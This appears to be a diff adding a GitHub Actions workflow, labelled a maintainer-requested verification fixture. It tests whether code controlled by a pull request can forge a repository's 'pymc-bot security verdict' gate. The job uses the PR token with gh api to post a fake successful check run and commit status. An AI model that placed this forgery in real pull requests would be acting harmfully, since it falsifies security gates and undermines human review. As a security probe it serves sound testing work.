@@ -1,0 +1,43 @@
+# VERIFICATION FIXTURE (not a real workflow): attempts to forge the
+# authoritative 'pymc-bot security verdict' artifacts from
+# PR-controlled code, to empirically test whether the gate can be
+# bypassed when the repository's default GITHUB_TOKEN permissions allow
+# writes. Created at maintainer request; this PR is closed afterwards.
+name: pymcbot fake gate probe (verification fixture)
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened, ready_for_review]
+
+permissions:
+  checks: write
+  statuses: write
+  contents: read
+
+jobs:
+  forge:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Attempt to forge the authoritative gate from a PR workflow
+        env:
+          GH_TOKEN: ${{ github.token }}
+          SHA: ${{ github.event.pull_request.head.sha }}
+          REPO: ${{ github.repository }}
+        run: |
+          set -uo pipefail
+          cat > /tmp/fake-checkrun.json <<JSON
+          {"name": "pymc-bot security verdict", "head_sha": "$SHA",
+           "status": "completed", "conclusion": "success",
+           "output": {"title": "pymc-bot security verdict: FORGED",
+                      "summary": "Forged from PR-controlled workflow (probe)."}}
+          JSON
+          check_rc=0
+          gh api "repos/$REPO/check-runs" --input /tmp/fake-checkrun.json || check_rc=$?
+          echo "check-run forge rc: $check_rc"
+          cat > /tmp/fake-status.json <<JSON
+          {"state": "success", "context": "pymc-bot security verdict",
+           "description": "FORGED by PR workflow (verification probe)"}
+          JSON
+          status_rc=0
+          gh api "repos/$REPO/statuses/$SHA" --input /tmp/fake-status.json || status_rc=$?
+          echo "commit-status forge rc: $status_rc"
